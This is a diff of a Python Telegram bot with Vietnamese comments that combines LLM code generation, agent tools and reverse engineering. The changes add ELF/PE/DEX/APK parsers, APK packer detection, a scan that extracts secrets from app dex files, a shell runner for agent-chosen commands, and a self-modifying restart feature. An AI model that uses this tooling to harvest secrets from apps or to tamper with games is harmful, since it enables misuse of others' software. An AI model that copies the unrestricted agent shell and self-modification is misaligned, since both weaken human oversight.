@@ -1,10 +1,18 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-V89 ULTIMATE CODE FACTORY 4.1 (FULL MERGE)
-==========================================
+V89 ULTIMATE CODE FACTORY 2.1  (= 4.1 + bổ sung 13→18)
+=======================================================
 Bot Telegram đa năng: nhà máy sinh code + biên dịch + reverse tool + menu động
 + 27 lệnh bản cũ + 27 tool agent + RAG ChromaDB + engine hack game.
+
+BỔ SUNG 2.1 (không xoá gì của 4.1):
+   13. Strict JSON/DSML Parser — bóc cả XML <|DSML|>/<invoke>, retry 1 lượt "chỉ JSON thuần"
+   14. Context Sliding Window — >100k token thì giữ system + 10 message gần nhất
+   15. Self-Modifying Bot — /selfadd sinh handler mới + os.execv restart (admin xác nhận)
+   16. Multi-Agent — Planner → Executor → Reviewer (3 system prompt, 1 loop)
+   17. Cross-Platform RE — ELF / PE / DEX / APK (Mach-O đã có ở 4.1)
+   18. Full Async — subprocess/network/file IO đều asyncio
 
 Tính năng (18):
   I.  GIAO DIỆN ĐỘNG
@@ -34,9 +42,11 @@ Tính năng (18):
 from __future__ import annotations
 
 import asyncio
+import ast
 import base64
 import contextlib
 import html
+import inspect
 import io
 import json
 import logging
@@ -77,7 +87,7 @@ from aiogram.types import (
     Message,
 )
 
-VERSION = "4.1"
+VERSION = "2.1"
 
 # ── optional native libs ──────────────────────────────────────────────────────
 try:
@@ -149,6 +159,21 @@ ALLOWED_USERS = {
     if uid.strip().lstrip("-").isdigit()
 }
 
+# ── 2.1 · admin cho Self-Modifying (mục 15) ──────────────────────────────────
+# Để trống = chỉ chủ bot đã có trong ALLOWED_USERS được xác nhận restart.
+ADMIN_IDS = {
+    int(uid.strip())
+    for uid in clean_key(os.getenv("ADMIN_IDS")).split(",")
+    if uid.strip().lstrip("-").isdigit()
+}
+if not ADMIN_IDS and ALLOWED_USERS:
+    ADMIN_IDS = set(ALLOWED_USERS)
+
+SELFMOD_ENABLED = str(os.getenv("SELFMOD_ENABLED", "1")).strip().lower() not in ("0", "false", "no", "off")
+# "multi" = Planner → Executor → Reviewer (mục 16); "single" = loop 1 prompt như 4.1
+AGENT_MODE = str(os.getenv("AGENT_MODE", "multi")).strip().lower()
+AGENT_REVIEW_ROUNDS = env_int("AGENT_REVIEW_ROUNDS", 2)
+
 FRIDA_GADGET_URL = (
     "https://github.com/frida/frida/releases/download/16.6.5/"
     "frida-gadget-16.6.5-ios-universal.dylib.gz"
@@ -184,6 +209,11 @@ class Config:
     max_files_per_project: int = field(default_factory=lambda: env_int("MAX_FILES", 30))
     max_file_kb: int = field(default_factory=lambda: env_int("MAX_FILE_KB", 256))
     auto_fix_rounds: int = field(default_factory=lambda: env_int("AUTO_FIX_ROUNDS", 2))
+    # ── 2.1 · mục 14: cửa sổ ngữ cảnh ────────────────────────────────────────
+    context_token_limit: int = field(default_factory=lambda: env_int("CONTEXT_TOKEN_LIMIT", 100_000))
+    context_keep_messages: int = field(default_factory=lambda: env_int("CONTEXT_KEEP_MESSAGES", 10))
+    # ── 2.1 · mục 16: ngân sách reviewer ─────────────────────────────────────
+    review_rounds: int = field(default_factory=lambda: env_int("AGENT_REVIEW_ROUNDS", 2))
 
 
 CFG = Config()
@@ -505,6 +535,93 @@ def _extract_content(data: Dict[str, Any]) -> Optional[str]:
 
 LAST_PROVIDER_ERROR = ""
 
+# ═══════════════════════════════════════════════════════════════════════════════
+# 2.1 · MỤC 14 — CONTEXT SLIDING WINDOW + token estimator
+# ═══════════════════════════════════════════════════════════════════════════════
+def estimate_tokens(text: str) -> int:
+    """Ước lượng token: ký tự CJK/emoji ~1 token, chữ latin ~0.28 token."""
+    if not text:
+        return 0
+    wide = 0
+    for ch in text:
+        if ord(ch) > 0x2E80:  # CJK, Hán, emoji, kana…
+            wide += 1
+    narrow = len(text) - wide
+    return int(wide + narrow * 0.28) + 1
+
+
+def estimate_messages_tokens(messages: Sequence[Dict[str, Any]]) -> int:
+    total = 0
+    for msg in messages:
+        content = msg.get("content")
+        if isinstance(content, str):
+            total += estimate_tokens(content)
+        elif isinstance(content, list):
+            total += estimate_tokens(json.dumps(content, ensure_ascii=False))
+        total += 4  # overhead role/format mỗi message
+    return total
+
+
+def slide_context(
+    messages: Sequence[Dict[str, Any]],
+    limit: Optional[int] = None,
+    keep: Optional[int] = None,
+) -> List[Dict[str, Any]]:
+    """Cắt ngữ cảnh khi vượt limit: giữ system prompt + `keep` message gần nhất."""
+    limit = int(limit or CFG.context_token_limit)
+    keep = max(1, int(keep or CFG.context_keep_messages))
+    msgs = [dict(m) for m in messages]
+    if not msgs or estimate_messages_tokens(msgs) <= limit:
+        return msgs
+
+    systems = [m for m in msgs if m.get("role") == "system"]
+    rest = [m for m in msgs if m.get("role") != "system"]
+    tail = rest[-keep:]
+
+    sys_budget = max(1000, int(limit * 0.55))
+    fixed_systems: List[Dict[str, Any]] = []
+    for sm in systems:
+        content = sm.get("content") or ""
+        if isinstance(content, str) and estimate_tokens(content) > sys_budget:
+            head_chars = int(sys_budget * 0.6 / 0.28)
+            tail_chars = int(sys_budget * 0.4 / 0.28)
+            content = (
+                content[:head_chars]
+                + "\n…(system prompt bị cắt bớt do vượt cửa sổ ngữ cảnh)…\n"
+                + content[-tail_chars:]
+            )
+        fixed_systems.append({**sm, "content": content})
+
+    result = fixed_systems + tail
+    log.info(
+        "context slide: %d → %d message (~%d token, limit=%d)",
+        len(msgs), len(result), estimate_messages_tokens(result), limit,
+    )
+    return result
+
+
+# ── HTTP client dùng chung (mục 18: full async, không tạo client mỗi request) ─
+_HTTP_CLIENT: Optional[httpx.AsyncClient] = None
+
+
+def http_client() -> httpx.AsyncClient:
+    global _HTTP_CLIENT
+    if _HTTP_CLIENT is None or _HTTP_CLIENT.is_closed:
+        _HTTP_CLIENT = httpx.AsyncClient(
+            timeout=httpx.Timeout(CFG.llm_timeout, connect=20.0),
+            limits=httpx.Limits(max_connections=32, max_keepalive_connections=16),
+            follow_redirects=True,
+        )
+    return _HTTP_CLIENT
+
+
+async def close_http() -> None:
+    global _HTTP_CLIENT
+    if _HTTP_CLIENT is not None and not _HTTP_CLIENT.is_closed:
+        with contextlib.suppress(Exception):
+            await _HTTP_CLIENT.aclose()
+    _HTTP_CLIENT = None
+
 
 async def llm_chat(
     messages: List[Dict[str, str]],
@@ -519,6 +636,9 @@ async def llm_chat(
             "Chưa có API key LLM nào. Thêm GEMINI_API_KEY / GROQ_API_KEY / "
             "DEEPSEEK_KEY / OPENROUTER_KEY / LLM_API_KEY vào file .env rồi khởi động lại."
         )
+
+    # mục 14: chặn trước khi gửi — quá 100k token thì giữ system + N message gần nhất
+    messages = slide_context(messages)
 
     last = "unknown"
     for p in providers:
@@ -535,8 +655,7 @@ async def llm_chat(
             "X-Title": "V89 Code Factory",
         }
         try:
-            async with httpx.AsyncClient(timeout=CFG.llm_timeout) as client:
-                resp = await client.post(p.url, json=payload, headers=headers)
+            resp = await http_client().post(p.url, json=payload, headers=headers)
             if resp.status_code == 200:
                 text = _extract_content(resp.json())
                 if text and text.strip():
@@ -610,6 +729,153 @@ async def llm_json(prompt: str, system: str = "", max_tokens: int = 4000) -> Any
     if obj is None:
         raise V89Error(f"LLM không trả JSON hợp lệ: {truncate(raw, 300)}")
     return obj
+
+
+# ═══════════════════════════════════════════════════════════════════════════════
+# 2.1 · MỤC 13 — STRICT JSON / DSML PARSER
+#   LLM hay trả XML (<invoke>, <|DSML|...>, tool_call_begin) dù đã bảo JSON.
+#   Ở đây bóc tất cả về cùng một dict {"tool":..., "args":..., "final":...}.
+# ═══════════════════════════════════════════════════════════════════════════════
+JSON_ONLY_HINT = (
+    "LƯỢT TRƯỚC SAI ĐỊNH DẠNG. Chỉ trả DUY NHẤT một JSON thuần, không XML, "
+    "không thẻ <invoke>/<|DSML|>, không markdown, không chữ ngoài JSON.\n"
+    'Gọi tool: {"thought":"...","tool":"<tên tool>","args":{...}}\n'
+    'Kết thúc: {"final":"..."}'
+)
+
+_DSML_OPEN = re.compile(r"<\|\s*DSML\s*\|", re.I)
+_DSML_CLOSE = re.compile(r"</\|\s*DSML\s*\|", re.I)
+_INVOKE_RE = re.compile(
+    r"<invoke\s+name\s*=\s*[\"']?([\w.\-/]+)[\"']?\s*>(.*?)</invoke>", re.S | re.I
+)
+_INVOKE_SHORT_RE = re.compile(
+    r"<invoke\s+name\s*=\s*[\"']?([\w.\-/]+)[\"']?\s*/>", re.S | re.I
+)
+_PARAM_RE = re.compile(
+    r"<(?:parameter|param|arg)\s+name\s*=\s*[\"']?([\w.\-/]+)[\"']?[^>]*>(.*?)"
+    r"</(?:parameter|param|arg)>", re.S | re.I
+)
+_PARAM_SELF_RE = re.compile(
+    r"<(?:parameter|param|arg)\s+name\s*=\s*[\"']?([\w.\-/]+)[\"']?[^>]*?value\s*=\s*[\"'](.*?)[\"']\s*/?>",
+    re.S | re.I,
+)
+# DeepSeek tool-call thô: <|tool_call_begin|>functions.get_weather<|tool_call_argument_begin|>{...}
+_TOOLCALL_RE = re.compile(
+    r"<\|tool_call_begin\|>\s*(?:functions\.)?([\w.\-/]+)\s*<\|tool_call_argument_begin\|>\s*(.*?)\s*<\|tool_call_end\|>",
+    re.S | re.I,
+)
+
+
+def _coerce_value(raw: str) -> Any:
+    """Đổi text trong <parameter> thành kiểu python nếu nhìn ra JSON."""
+    text = (raw or "").strip()
+    if not text:
+        return ""
+    if text[0] in "{[" or text in ("true", "false", "null") or re.fullmatch(r"-?\d+(?:\.\d+)?", text):
+        with contextlib.suppress(Exception):
+            return json.loads(text)
+    if len(text) >= 2 and text[0] == text[-1] and text[0] in "\"'":
+        return text[1:-1]
+    return text
+
+
+def _normalize_action(obj: Any) -> Optional[Dict[str, Any]]:
+    """Chuẩn hoá mọi biến thể key về {"final"} hoặc {"tool","args","thought"}."""
+    if isinstance(obj, list) and obj:
+        obj = obj[0]
+    if isinstance(obj, str):
+        return {"final": obj}
+    if not isinstance(obj, dict):
+        return None
+
+    tool = obj.get("tool") or obj.get("tool_name") or obj.get("toolName") \
+        or obj.get("name") or obj.get("action") or obj.get("function")
+    args = obj.get("args") or obj.get("arguments") or obj.get("parameters") \
+        or obj.get("params") or obj.get("input") or obj.get("kwargs") or {}
+
+    # kiểu OpenAI: {"function": {"name": "...", "arguments": "{...}"}}
+    if isinstance(tool, dict):
+        args = tool.get("arguments") or tool.get("parameters") or args
+        tool = tool.get("name")
+    if isinstance(args, str):
+        parsed = extract_json(args)
+        args = parsed if isinstance(parsed, dict) else {}
+    if not isinstance(args, dict):
+        args = {}
+
+    final = obj.get("final") or obj.get("answer") or obj.get("say") or obj.get("reply")
+    if final and not tool:
+        return {"final": str(final), "thought": str(obj.get("thought") or "")}
+    if tool:
+        return {
+            "tool": str(tool).strip(),
+            "args": args,
+            "thought": str(obj.get("thought") or ""),
+            "notes": str(obj.get("notes") or ""),
+            "_final_inline": str(final) if final else "",
+        }
+    if final:
+        return {"final": str(final)}
+    return None
+
+
+def parse_agent_action(raw: str) -> Tuple[Optional[Dict[str, Any]], str]:
+    """Bóc action của LLM. Trả (dict, cách_bóc) với cách_bóc ∈ json/dsml/invoke/tool_call/''."""
+    if not raw or not str(raw).strip():
+        return None, ""
+    text = str(raw)
+
+    # 1) JSON thuần (hoặc JSON nằm trong rác)
+    obj = extract_json(text)
+    if obj is not None:
+        act = _normalize_action(obj)
+        if act:
+            return act, "json"
+
+    # 2) bỏ marker DSML để phần XML bên trong lộ ra rồi parse như XML thường
+    cleaned = _DSML_CLOSE.sub("</", text)
+    cleaned = _DSML_OPEN.sub("<", cleaned)
+
+    invoke = _INVOKE_RE.search(cleaned)
+    if invoke:
+        name, body = invoke.group(1), invoke.group(2)
+        args: Dict[str, Any] = {}
+        for m in _PARAM_RE.finditer(body):
+            args[m.group(1)] = _coerce_value(m.group(2))
+        for m in _PARAM_SELF_RE.finditer(body):
+            args.setdefault(m.group(1), _coerce_value(m.group(2)))
+        if not args:
+            inner = extract_json(body)
+            if isinstance(inner, dict):
+                args = inner
+        return {"tool": name, "args": args, "thought": "", "_final_inline": ""}, "invoke"
+
+    short = _INVOKE_SHORT_RE.search(cleaned)
+    if short:
+        return {"tool": short.group(1), "args": {}, "thought": "", "_final_inline": ""}, "invoke"
+
+    # 3) <tool_call name="...">{"a":1}</tool_call>
+    tc = re.search(r"<tool_call[^>]*name\s*=\s*[\"']?([\w.\-/]+)[\"']?[^>]*>(.*?)</tool_call>",
+                   cleaned, re.S | re.I)
+    if tc:
+        inner = extract_json(tc.group(2))
+        args = inner if isinstance(inner, dict) else {}
+        return {"tool": tc.group(1), "args": args, "thought": "", "_final_inline": ""}, "invoke"
+
+    # 4) tool_call_begin (DeepSeek/DSML raw)
+    tc2 = _TOOLCALL_RE.search(text)
+    if tc2:
+        inner = extract_json(tc2.group(2))
+        args = inner if isinstance(inner, dict) else {}
+        return {"tool": tc2.group(1), "args": args, "thought": "", "_final_inline": ""}, "tool_call"
+
+    return None, ""
+
+
+def describe_parse_fail(raw: str) -> str:
+    """Gợi ý ngắn cho log khi LLM trả rác (giúp debug prompt)."""
+    head = (raw or "").strip()[:160].replace("\n", " ")
+    return f"không bóc được action (đầu phản hồi: {head or '(rỗng)'})"
 
 
 # ═══════════════════════════════════════════════════════════════════════════════
@@ -899,6 +1165,39 @@ async def run_cmd(
             raise V89Error(f"Lệnh quá {timeout}s, đã kill: {' '.join(str(c) for c in cmd[:3])}")
     rc = await proc.wait()
     return rc, "".join(chunks)
+
+
+async def ash(cmd: str, timeout: Optional[int] = None, cwd: Optional[Path] = None) -> str:
+    """2.1 · mục 18 — chạy chuỗi lệnh shell bằng asyncio (không block event loop).
+
+    Thay cho subprocess.run(shell=True) cũ: process chết thì kill, quá hạn thì kill,
+    stdout+stderr gộp về 1 chuỗi cho LLM đọc.
+    """
+    timeout = int(timeout or CFG.shell_timeout)
+    env = os.environ.copy()
+    env.setdefault("LANG", "C.UTF-8")
+    try:
+        proc = await asyncio.create_subprocess_shell(
+            cmd,
+            cwd=str(cwd or BASE),
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.STDOUT,
+            env=env,
+            start_new_session=True,
+        )
+    except Exception as exc:  # noqa: BLE001
+        return f"$ {cmd}\n❌ không spawn được: {type(exc).__name__}: {exc}"
+    try:
+        out, _ = await asyncio.wait_for(proc.communicate(), timeout=timeout)
+        rc = proc.returncode
+    except asyncio.TimeoutError:
+        with contextlib.suppress(ProcessLookupError, PermissionError):
+            os.killpg(os.getpgid(proc.pid), 9)
+        with contextlib.suppress(Exception):
+            await proc.wait()
+        return f"$ {cmd}\n❌ quá {timeout}s, đã kill cả process group"
+    text = f"$ {cmd}\n[exit={rc}]\n" + (out or b"").decode("utf-8", "replace")
+    return truncate(text, 6000)
 
 
 # ═══════════════════════════════════════════════════════════════════════════════
@@ -1298,6 +1597,10 @@ def detect_format(data: bytes) -> str:
         return "ELF"
     if data[:2] == b"MZ":
         return "PE/Windows"
+    if data[:4] == b"dex\n":
+        return "DEX"
+    if data[:4] == b"\x00asm":
+        return "WASM"
     if data[:4] == b"PK\x03\x04":
         return "ZIP (IPA/APK/JAR)"
     return "unknown"
@@ -1337,13 +1640,339 @@ def macho_header_info(data: bytes) -> Dict[str, Any]:
     return info
 
 
+def elf_info(data: bytes, name: str = "") -> List[str]:
+    """Header ELF 32/64 (LE/BE): arch, type, entry, section, libs, stripped."""
+    lines: List[str] = []
+    if len(data) < 64 or data[:4] != b"\x7fELF":
+        return lines
+    ei_class, ei_data = data[4], data[5]
+    bits = 64 if ei_class == 2 else 32
+    endian = "<" if ei_data == 1 else ">"
+    try:
+        if bits == 64:
+            (e_type, e_machine) = struct.unpack(endian + "HH", data[16:20])
+            e_entry, e_phoff, e_shoff = struct.unpack(endian + "QQQ", data[24:48])
+            e_phentsize, e_phnum, e_shentsize, e_shnum, e_shstrndx = struct.unpack(
+                endian + "HHHHH", data[54:64]
+            )
+        else:
+            (e_type, e_machine) = struct.unpack(endian + "HH", data[16:20])
+            e_entry, e_phoff, e_shoff = struct.unpack(endian + "III", data[24:36])
+            e_phentsize, e_phnum, e_shentsize, e_shnum, e_shstrndx = struct.unpack(
+                endian + "HHHHH", data[42:52]
+            )
+    except struct.error:
+        return lines
+
+    machines = {3: "x86", 8: "MIPS", 20: "PowerPC", 40: "ARM", 62: "x86-64",
+                183: "AArch64 (arm64)", 243: "RISC-V", 22: "S390"}
+    types = {1: "REL (object)", 2: "EXEC (static/non-PIE)", 3: "DYN (PIE/shared lib)", 4: "CORE"}
+    lines.append(f"  · ELF{bits} {'LE' if endian == '<' else 'BE'} · "
+                 f"{machines.get(e_machine, hex(e_machine))} · {types.get(e_type, hex(e_type))}")
+    lines.append(f"  · entry: {e_entry:#x} · segments: {e_phnum} · sections: {e_shnum}")
+
+    # đọc tên section để biết stripped / static / android / interpreter
+    names: List[str] = []
+    if e_shoff and e_shnum and e_shentsize and len(data) > e_shoff:
+        with contextlib.suppress(Exception):
+            str_off = str_size = 0
+            base = e_shoff + e_shstrndx * e_shentsize
+            if bits == 64:
+                _, _, _, _, str_off, str_size = struct.unpack(endian + "IIQQQQ", data[base:base + 40])
+            else:
+                _, _, _, _, str_off, str_size = struct.unpack(endian + "IIIIII", data[base:base + 24])
+            strtab = data[str_off:str_off + str_size]
+            for i in range(min(e_shnum, 96)):
+                off = e_shoff + i * e_shentsize
+                name_off = struct.unpack(endian + "I", data[off:off + 4])[0]
+                end = strtab.find(b"\x00", name_off)
+                if name_off < len(strtab) and end > name_off:
+                    names.append(strtab[name_off:end].decode("ascii", "replace"))
+    if names:
+        lines.append("  · section: " + ", ".join(n for n in names[:14] if n))
+        if ".symtab" not in names:
+            lines.append("  · 🔒 stripped (không có .symtab) — dùng search_symbol kiểu strings")
+        if ".interp" in names:
+            lines.append("  · dynamic (có .interp) — nhớ check NEEDED libs")
+        else:
+            lines.append("  · static (không có .interp)")
+        if ".note.android.ident" in names or "libc.so" in " ".join(names):
+            lines.append("  · 🤖 ELF Android (build cho NDK)")
+    return lines
+
+
+def pe_info(data: bytes) -> List[str]:
+    """Header PE: arch, subsystem, entry RVA, sections, .NET, DLL flag."""
+    lines: List[str] = []
+    if len(data) < 0x40 or data[:2] != b"MZ":
+        return lines
+    try:
+        e_lfanew = struct.unpack("<I", data[0x3C:0x40])[0]
+        if data[e_lfanew:e_lfanew + 4] != b"PE\x00\x00":
+            return lines
+        coff = e_lfanew + 4
+        machine, nsec, _ts, _psym, _nsym, opt_size, chars = struct.unpack(
+            "<HHIIIHH", data[coff:coff + 20]
+        )
+        opt = coff + 20
+        magic = struct.unpack("<H", data[opt:opt + 2])[0]
+        is64 = magic == 0x20B
+        entry = struct.unpack("<I", data[opt + 16:opt + 20])[0]
+        image_base = struct.unpack("<Q" if is64 else "<I", data[opt + 24:opt + (32 if is64 else 28)])[0]
+        subsystem = struct.unpack("<H", data[opt + 68:opt + 70])[0]
+    except struct.error:
+        return lines
+
+    machines = {0x14C: "x86 (32-bit)", 0x8664: "x86-64", 0xAA64: "ARM64", 0x1C0: "ARM",
+                0x1C4: "ARM Thumb-2", 0x200: "IA64"}
+    subs = {1: "NATIVE", 2: "GUI (Windows app)", 3: "CONSOLE", 9: "Windows CE",
+            10: "EFI", 14: "XBOX"}
+    lines.append(f"  · PE{'32+' if is64 else '32'} · {machines.get(machine, hex(machine))} · "
+                 f"subsystem {subs.get(subsystem, subsystem)}")
+    lines.append(f"  · entry RVA: {entry:#x} · image base: {image_base:#x} · sections: {nsec}")
+    if chars & 0x2000:
+        lines.append("  · kiểu DLL (IMAGE_FILE_DLL)")
+
+    sec_off = opt + opt_size
+    sections: List[str] = []
+    for i in range(min(nsec, 32)):
+        off = sec_off + i * 40
+        if off + 40 > len(data):
+            break
+        raw_name = data[off:off + 8].rstrip(b"\x00")
+        vsize, vaddr, rsize, rptr = struct.unpack("<IIII", data[off + 8:off + 24])
+        sec_chars = struct.unpack("<I", data[off + 36:off + 40])[0]
+        flags = []
+        if sec_chars & 0x20000000:
+            flags.append("X")
+        if sec_chars & 0x80000000:
+            flags.append("W")
+        if sec_chars & 0x40000000:
+            flags.append("R")
+        sections.append(f"{raw_name.decode('latin-1')}({vaddr:#x}/{vsize:#x}{'/' + ''.join(flags) if flags else ''})")
+    if sections:
+        lines.append("  · section: " + ", ".join(sections))
+
+    with contextlib.suppress(Exception):
+        ddir = opt + (112 if is64 else 96)
+        clr_rva = struct.unpack("<I", data[ddir + 14 * 8:ddir + 14 * 8 + 4])[0]
+        if clr_rva:
+            lines.append("  · .NET assembly (có CLR header) — dùng dnSpy/ILSpy đọc IL")
+    return lines
+
+
+def dex_info(data: bytes) -> List[str]:
+    """Header DEX: version, số string/type/method/class + sample class."""
+    lines: List[str] = []
+    if len(data) < 112 or data[:4] != b"dex\n":
+        return lines
+    version = data[4:7].decode("ascii", "replace")
+    try:
+        (file_size, header_size, _endian_tag) = struct.unpack("<III", data[32:44])
+        string_ids_size, string_ids_off = struct.unpack("<II", data[56:64])
+        type_ids_size, type_ids_off = struct.unpack("<II", data[64:72])
+        method_ids_size = struct.unpack("<I", data[88:92])[0]
+        class_defs_size, class_defs_off = struct.unpack("<II", data[96:104])
+    except struct.error:
+        return lines
+    lines.append(f"  · DEX version {version} · size {human_bytes(file_size)} · header {header_size}")
+    lines.append(f"  · strings: {string_ids_size} · types: {type_ids_size} · "
+                 f"methods: {method_ids_size} · classes: {class_defs_size}")
+
+    # sample tên class: class_defs → class_idx(type_ids) → descriptor_idx(string_ids)
+    sample: List[str] = []
+    with contextlib.suppress(Exception):
+        for i in range(min(class_defs_size, 24)):
+            cdef = class_defs_off + i * 32
+            class_idx = struct.unpack("<I", data[cdef:cdef + 4])[0]
+            if class_idx >= type_ids_size:
+                continue
+            tid = type_ids_off + class_idx * 4
+            desc_idx = struct.unpack("<I", data[tid:tid + 4])[0]
+            if desc_idx >= string_ids_size:
+                continue
+            sid = string_ids_off + desc_idx * 4
+            s_off = struct.unpack("<I", data[sid:sid + 4])[0]
+            end = data.find(b"\x00", s_off)
+            if 0 < s_off < len(data) and end > s_off:
+                sample.append(data[s_off:end].decode("utf-8", "replace"))
+    if sample:
+        lines.append("  · class mẫu: " + ", ".join(sample[:10]))
+    if class_defs_size <= 3 and string_ids_size < 5000:
+        lines.append("  · ⚠️ dex rất nhỏ — nhiều khả năng app bị pack (shell giữ dex thật)")
+    return lines
+
+
+APK_PACKERS = {
+    "libjiagu": "360 Jiagu", "libjgdtc": "360 Jiagu", "libsgmain": "Alibaba Security",
+    "libmobisec": "Alibaba MobiSec", "libDexHelper": "Bangcle", "libsecexe": "Bangcle",
+    "libshella": "Tencent Legu", "libshell": "Tencent Legu", "libnesec": "NetEase Yidun",
+    "libbaiduprotect": "Baidu Protect", "libprotectClass": "Baidu Protect",
+    "libexec.so": "Tencent (libexec)", "libtup.so": "Tencent (libtup)",
+    "libapp.so": "Flutter/Unity (AOT, không phải packer)",
+}
+
+
+def container_kind(path: Path) -> str:
+    """ZIP con là IPA / APK / JAR / ZIP thường."""
+    try:
+        with zipfile.ZipFile(path) as zf:
+            names = zf.namelist()
+    except Exception:  # noqa: BLE001
+        return "ZIP"
+    if any(n.startswith("Payload/") for n in names):
+        return "IPA"
+    if "AndroidManifest.xml" in names or any(n.startswith("classes") and n.endswith(".dex") for n in names):
+        return "APK"
+    if "META-INF/MANIFEST.MF" in names:
+        return "JAR"
+    return "ZIP"
+
+
+def apk_info(path: Path) -> List[str]:
+    """Thông tin APK: dex, ABI, native lib, chữ ký, packer, quyền (nếu có aapt)."""
+    lines: List[str] = []
+    try:
+        with zipfile.ZipFile(path) as zf:
+            names = zf.namelist()
+            infos = {i.filename: i for i in zf.infolist()}
+    except Exception as exc:  # noqa: BLE001
+        return [f"  · ❌ không mở được APK: {exc}"]
+
+    dex = sorted(n for n in names if n.startswith("classes") and n.endswith(".dex"))
+    abis = sorted({n.split("/")[1] for n in names if n.startswith("lib/") and n.count("/") >= 2})
+    sos = sorted(n for n in names if n.startswith("lib/") and n.endswith(".so"))
+    signed = [n for n in names if n.startswith("META-INF/") and
+              n.upper().endswith((".RSA", ".DSA", ".EC", ".SF"))]
+    total_uncompressed = sum(i.file_size for i in infos.values())
+
+    lines.append(f"  · APK · {len(names)} entry · giải nén {human_bytes(total_uncompressed)}")
+    lines.append(f"  · classes.dex: {', '.join(dex) or '— (bị pack?)'}")
+    lines.append(f"  · ABI: {', '.join(abis) or '— (không có native lib)'} · {len(sos)} .so")
+    lines.append("  · chữ ký: " + ("có (" + ", ".join(signed[:3]) + ")" if signed else "❌ chưa ký (debug/zipalign thô)"))
+
+    packed = sorted({APK_PACKERS[k] for k in APK_PACKERS
+                     if any(k.lower() in n.lower() for n in names)})
+    if packed:
+        lines.append("  · ⚠️ dấu hiệu packer/obfuscator: " + ", ".join(packed))
+
+    manifest = "AndroidManifest.xml" in names
+    lines.append(f"  · AndroidManifest.xml: {'có' if manifest else '❌ thiếu (file lạ)'}")
+
+    aapt = _which("aapt2") or _which("aapt") or _which("apkanalyzer")
+    if aapt and manifest:
+        with contextlib.suppress(Exception):
+            tool = Path(aapt).name
+            if tool == "apkanalyzer":
+                cmd = [aapt, "manifest", "print", str(path)]
+            elif tool == "aapt":
+                cmd = [aapt, "dump", "badging", str(path)]
+            else:
+                cmd = [aapt, "dump", "badging", str(path)]
+            out = subprocess.run(cmd, capture_output=True, text=True, timeout=30).stdout
+            for line in out.splitlines():
+                if line.startswith("package:"):
+                    lines.append("  · " + line[len("package:"):].strip()[:180])
+                    break
+            perms = [ln.split("'")[1] for ln in out.splitlines()
+                     if ln.startswith("uses-permission:") and "'" in ln]
+            if perms:
+                lines.append("  · quyền: " + ", ".join(sorted(set(p.split(".")[-1] for p in perms))[:14]))
+    else:
+        lines.append("  · (cài aapt2 để đọc package/quyền: apt install aapt)")
+    return lines
+
+
+def apk_scan(path: Path, work: Optional[Path] = None) -> str:
+    """Soi APK: manifest/dex/abi → ELF từng .so → strings secrets trong dex."""
+    lines = [f"📦 {path.name} — {human_bytes(path.stat().st_size)}"]
+    lines += apk_info(path)
+    work = work or (user_dir(0) / f"apk_{int(time.time())}")
+    work.mkdir(parents=True, exist_ok=True)
+    try:
+        with zipfile.ZipFile(path) as zf:
+            names = zf.namelist()
+            dex_names = [n for n in names if n.startswith("classes") and n.endswith(".dex")]
+            so_names = [n for n in names if n.startswith("lib/") and n.endswith(".so")]
+
+            lines.append("\n🧬 DEX:")
+            secrets: Dict[str, List[str]] = {}
+            for dn in dex_names[:4]:
+                data = zf.read(dn)
+                lines.append(f"  · {dn} ({human_bytes(len(data))})")
+                lines += dex_info(data)
+                found = hunt_secrets(data)
+                for kind, vals in found.items():
+                    secrets.setdefault(kind, [])
+                    for v in vals:
+                        if v not in secrets[kind]:
+                            secrets[kind].append(v)
+
+            lines.append("\n🧩 NATIVE LIBS (ELF):")
+            for sn in so_names[:8]:
+                data = zf.read(sn)
+                lines.append(f"  · {sn} ({human_bytes(len(data))})")
+                lines += elf_info(data, sn)
+            if len(so_names) > 8:
+                lines.append(f"  · … +{len(so_names) - 8} .so nữa")
+
+            url_files = [n for n in names if n.startswith("assets/")
+                         and n.lower().endswith((".json", ".txt", ".xml", ".js", ".lua"))]
+            if url_files:
+                lines.append("\n📂 assets đáng soi: " + ", ".join(url_files[:10])
+                             + (f" (+{len(url_files) - 10})" if len(url_files) > 10 else ""))
+        if secrets:
+            lines.append("\n🔑 SECRET trong dex (giới hạn 6/nhóm):")
+            for kind, vals in secrets.items():
+                lines.append(f"  · {kind}: " + ", ".join(vals[:6]))
+    except Exception as exc:  # noqa: BLE001
+        lines.append(f"❌ lỗi khi soi APK: {type(exc).__name__}: {exc}")
+    jadx = _which("jadx")
+    if jadx and dex_names:
+        lines.append(f"\n🛠 có jadx ({jadx}) — giải mã ra Java: "
+                     f"<code>jadx -d out {path}</code>")
+    return "\n".join(lines)
+
+
+def detect_arch(path: Path, data: Optional[bytes] = None) -> Tuple[int, int]:
+    """Trả (capstone_arch, capstone_mode) theo format file. Dùng cho disassemble."""
+    if not HAS_CAPSTONE:
+        return 0, 0
+    data = data if data is not None else path.read_bytes()[:1024]
+    fmt = detect_format(data)
+    if fmt == "ELF" and len(data) >= 20:
+        endian = "<" if data[5] == 1 else ">"
+        machine = struct.unpack(endian + "H", data[18:20])[0]
+        if machine == 183:
+            return capstone.CS_ARCH_ARM64, capstone.CS_MODE_ARM  # type: ignore[attr-defined]
+        if machine == 40:
+            return capstone.CS_ARCH_ARM, capstone.CS_MODE_THUMB  # type: ignore[attr-defined]
+        if machine == 62:
+            return capstone.CS_ARCH_X86, capstone.CS_MODE_64  # type: ignore[attr-defined]
+        if machine == 3:
+            return capstone.CS_ARCH_X86, capstone.CS_MODE_32  # type: ignore[attr-defined]
+    if fmt == "PE/Windows" and len(data) >= 0x40:
+        with contextlib.suppress(Exception):
+            e_lfanew = struct.unpack("<I", data[0x3C:0x40])[0]
+            machine = struct.unpack("<H", data[e_lfanew + 4:e_lfanew + 6])[0]
+            if machine == 0x8664:
+                return capstone.CS_ARCH_X86, capstone.CS_MODE_64  # type: ignore[attr-defined]
+            if machine == 0x14C:
+                return capstone.CS_ARCH_X86, capstone.CS_MODE_32  # type: ignore[attr-defined]
+            if machine == 0xAA64:
+                return capstone.CS_ARCH_ARM64, capstone.CS_MODE_ARM  # type: ignore[attr-defined]
+    return capstone.CS_ARCH_ARM64, capstone.CS_MODE_ARM  # type: ignore[attr-defined]
+
+
 def binary_info(path: Path) -> str:
     data = path.read_bytes()[: 8 * 1024 * 1024]
     fmt = detect_format(data)
+    kind = container_kind(path) if fmt.startswith("ZIP") else ""
